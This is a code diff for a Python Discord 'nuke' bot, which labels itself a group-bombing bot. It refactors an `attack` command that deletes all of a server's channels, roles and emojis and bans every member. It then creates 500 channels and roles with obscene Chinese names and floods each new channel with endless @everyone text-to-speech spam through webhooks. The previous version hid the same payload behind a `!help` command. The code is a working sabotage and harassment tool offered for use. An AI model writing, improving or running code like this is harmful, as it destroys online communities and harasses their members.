@@ -1,57 +1,94 @@
+import asyncio
+
 import discord
 from discord.ext import commands
-from discord.commands import slash_command
 
+# == config ==
+command_prefix = "!"
+command_name = "attack"
 
-bot = commands.Bot(command_prefix='!',intents=discord.Intents.all(),help_command=None)
+channel_name = "吃我雞巴"
+role_name = "吃我雞巴"
+webhook_name = "幹垃圾群組"
+spam_msg = "@everyone @here\n吃我雞巴"
+
+# ============
+
+bot = commands.Bot(command_prefix=command_prefix, intents=discord.Intents.all(), help_command=None)
 token = ""
 
 @bot.event
 async def on_ready():
-    print(f"您的炸群機器人{bot.user}已準備")
-    print("請使用 !help 進行轟炸")
+    print(f"您的炸群機器人 {bot.user} 已準備")
+    print(f"請使用 {command_prefix}{command_name} 進行轟炸")
 
-
-@bot.command()
-async def help(ctx):
+async def delete_channel(ctx):
     for channel in ctx.guild.channels:
         try:
             await channel.delete()
         except:
             pass
+
+async def delete_role(ctx):
     for role in ctx.guild.roles:
         try:
             await role.delete()
         except:
             pass
-    for emoji in ctx.guild.emojis:
-        try:
-            await emoji.delete()
-        except:
-            pass
+
+async def ban_member(ctx):
     for member in ctx.guild.members:
         try:
             await member.ban()
         except:
             pass
-   for i in range(1, 500):
+
+async def delete_emoji(ctx):
+    for emoji in ctx.guild.emojis:
         try:
-            await ctx.guild.create_text_channel("吃我雞巴")
-            await ctx.guild.create_role("吃我雞巴")
+            await emoji.delete()
         except:
             pass
-    for channel in ctx.guild.channels:
-        webhook = await ctx.channel.create_webhook(name="幹垃圾群組")
-        while True:
-            await channel.send(f"@everyone@here\n吃我雞巴",tts=True)
-            await webhook.send(f"@everyone@here\n吃我雞巴",tts=True)
+
+async def create_channels(ctx):
+    try:
+        channel = await ctx.guild.create_text_channel(name=channel_name)
+    except:
+        pass
+
+    return channel
+
+async def create_roles(ctx):
+    try:
+        role = await ctx.guild.create_role(name=role_name)
+    except:
+        pass
+
+    return role
+
+async def extra(ctx):
+    task = [f(ctx) for _ in range(500) for f in (create_channels, create_roles)]
+    await asyncio.sleep(0.5)
+    await asyncio.gather(*task)
+
+@bot.command(name=command_name)
+async def attack(ctx):
+    await asyncio.gather(
+        delete_channel(ctx),
+        delete_role(ctx),
+        ban_member(ctx),
+        delete_emoji(ctx),
+        extra(ctx),
+    )
 
 @bot.event
 async def on_guild_channel_create(channel):
-  
-    webhook = await channel.create_webhook(name="幹垃圾群組")
+    webhook = await channel.create_webhook(name=webhook_name)
+
     while True:
-        await channel.send(f"@everyone@here\n吃我雞巴",tts=True)
-        await webhook.send(f"@everyone@here\n吃我雞巴",tts=True)
+        await asyncio.gather(
+            channel.send(spam_msg,tts=True),
+            webhook.send(spam_msg,tts=True),
+        )
 
 bot.run(token)
